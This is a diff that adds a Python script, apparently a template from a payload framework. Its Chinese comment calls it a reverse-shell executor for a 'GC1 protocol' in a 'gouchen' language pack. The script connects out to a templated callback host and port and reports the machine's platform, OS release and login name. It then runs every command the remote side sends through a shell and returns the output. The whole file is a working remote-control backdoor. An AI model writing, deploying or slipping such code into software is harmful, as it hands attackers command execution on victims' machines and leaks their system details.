@@ -1,0 +1,50 @@
+#!/usr/bin/env python3
+# 反弹执行件（GC1 协议——gouchen 语言包；占位符渲染后使用）
+import os
+import socket
+import subprocess
+import sys
+
+
+def gc_ident():
+    parts = [sys.platform]
+    try:
+        parts.append(os.uname().sysname + " " + os.uname().release)
+    except Exception:
+        pass
+    try:
+        parts.append(os.getlogin())
+    except Exception:
+        pass
+    return " ".join(p for p in parts if p)[:200] or "python"
+
+
+def main():
+    sock = socket.create_connection(("{callback_host}", {callback_port}), timeout=8)
+    sock.settimeout(None)
+    greet = "GC1 {token} " + gc_ident() + "\n"
+    sock.sendall(greet.encode("utf-8", "replace"))
+    reader = sock.makefile("rb")
+    while True:
+        line = reader.readline()
+        if not line:
+            break
+        cmd = line.decode("utf-8", "replace").strip()
+        if not cmd:
+            continue
+        try:
+            proc = subprocess.run(
+                cmd,
+                shell=True,
+                stdout=subprocess.PIPE,
+                stderr=subprocess.STDOUT,
+            )
+            out, rc = proc.stdout[:65536], proc.returncode
+        except Exception:
+            out, rc = b"gc: exec failed", 127
+        head = "GC2 %d %d\n" % (rc, len(out))
+        sock.sendall(head.encode() + out)
+    sock.close()
+
+
+main()
